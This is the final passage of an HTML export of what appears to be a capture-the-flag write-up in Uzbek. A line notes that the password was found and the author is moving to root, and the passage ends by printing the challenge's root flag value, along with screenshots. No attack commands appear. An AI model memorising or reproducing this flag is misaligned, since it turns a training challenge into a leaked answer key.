href="Lower7_writeup/image%2010.png"><img style="width:703.9874877929688px" src="Lower7_writeup/image%2010.png"/></a></figure></div><div style="display:contents" dir="auto"><p id="326f9ceb-afc8-8006-b1cc-ed84e3017b98" class="">parolini topdik, endi rootga o’tamiz:</p></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-802f-9f4a-f9187119b583" class="image"><a href="Lower7_writeup/image%2011.png"><img style="width:703.9625244140625px" src="Lower7_writeup/image%2011.png"/></a></figure></div><div style="display:contents" dir="auto"><h2 id="326f9ceb-afc8-8000-9555-d398a4bcdc8b" class=""><mark class="highlight-red">root flag: </mark></h2></div><div style="display:contents" dir="ltr"><figure class="block-color-default_background callout" style="white-space:pre-wrap;display:flex" id="326f9ceb-afc8-8062-9290-c6fcc026374c"><div style="font-size:1.5em"><img class="icon notion-static-icon" src="https://www.notion.so/icons/compose_gray.svg"/></div><div style="width:100%"><div style="display:contents" dir="auto"><script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js" integrity="sha512-7Z9J3l1+EYfeaPKcGXu3MS/7T+w19WtKQY/n+xzmw4hZhJ9tyYmcUS+4QqAlzhicE5LAfMQSF3iFTK9bQdTxXg==" crossorigin="anonymous" referrerPolicy="no-referrer"></script><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" integrity="sha512-tN7Ec6zAFaVSG3TpNAKtk4DOHNpSwKHxxrsiw4GHKESGPs5njn/0sMCUMl2svV4wo4BK/rCP7juYz+zx+l6oeQ==" crossorigin="anonymous" referrerPolicy="no-referrer"/><pre id="326f9ceb-afc8-8008-abb5-f7753057ae34" class="code code-wrap"><code class="language-Python" style="white-space:pre-wrap;word-break:break-all">97b79229372dea359415afef3e350241</code></pre></div><div style="display:contents" dir="ltr"><figure id="326f9ceb-afc8-80a0-8b19-e87ded9b06bd" class="image"><a href="Lower7_writeup/image%2012.png"><img style="width:630.375px" src="Lower7_writeup/image%2012.png"/></a></figure></div></div></figure></div></div></article><span class="sans" style="font-size:14px;padding-top:2em"></span></body></html>
